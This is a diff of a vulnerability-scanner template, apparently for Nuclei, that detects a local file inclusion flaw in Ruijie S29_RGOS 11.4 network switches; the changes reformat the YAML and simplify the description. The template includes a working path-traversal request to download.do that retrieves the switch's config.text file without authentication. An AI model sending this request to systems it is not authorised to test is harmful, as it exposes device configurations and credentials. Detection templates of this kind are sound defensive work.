@@ -4,9 +4,9 @@ info:
   name: Ruijie Networks Switch eWeb S29_RGOS 11.4 - Local File Inclusion
   author: pikpikcu
   severity: high
-  description: Ruijie Networks Switch eWeb S29_RGOS 11.4 is vulnerable to local file inclusion and allows remote unauthenticated attackers to access locally stored files and retrieve their content via the 'download.do' endpoint.
+  description: A network switch (Ruijie Networks S29_RGOS 11.4) has a flaw allowing unauthorized access to its internal files. This could expose sensitive system information, increasing the risk of unauthorized access or system compromise. The IT team should update the switch firmware or apply vendor-provided patches.
   reference:
-    - https://exploit-db.com/exploits/48755
+  - https://exploit-db.com/exploits/48755
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -16,25 +16,25 @@ info:
   tags: ruijie,lfi,edb,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/download.do?file=../../../../config.text"
+- method: GET
+  path:
+  - "{{BaseURL}}/download.do?file=../../../../config.text"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        words:
-          - 'filename="config.text"'
-          - "Content-Type: application/octet-stream"
-        part: header
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - 'filename="config.text"'
+    - "Content-Type: application/octet-stream"
+    part: header
 
-      - type: word
-        words:
-          - "version S29_RGOS 11.4"
-        part: body
-        condition: and
+  - type: word
+    words:
+    - "version S29_RGOS 11.4"
+    part: body
+    condition: and
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4b0a00483046022100826fbaa69e6e51945156571414e36410856348042d42165a750a92796e126f97022100cabb99f90eda95728dc42e7689a5eeea071951b30a07a119dc992c810741b677:922c64590222798bb761d5b6d8e72950
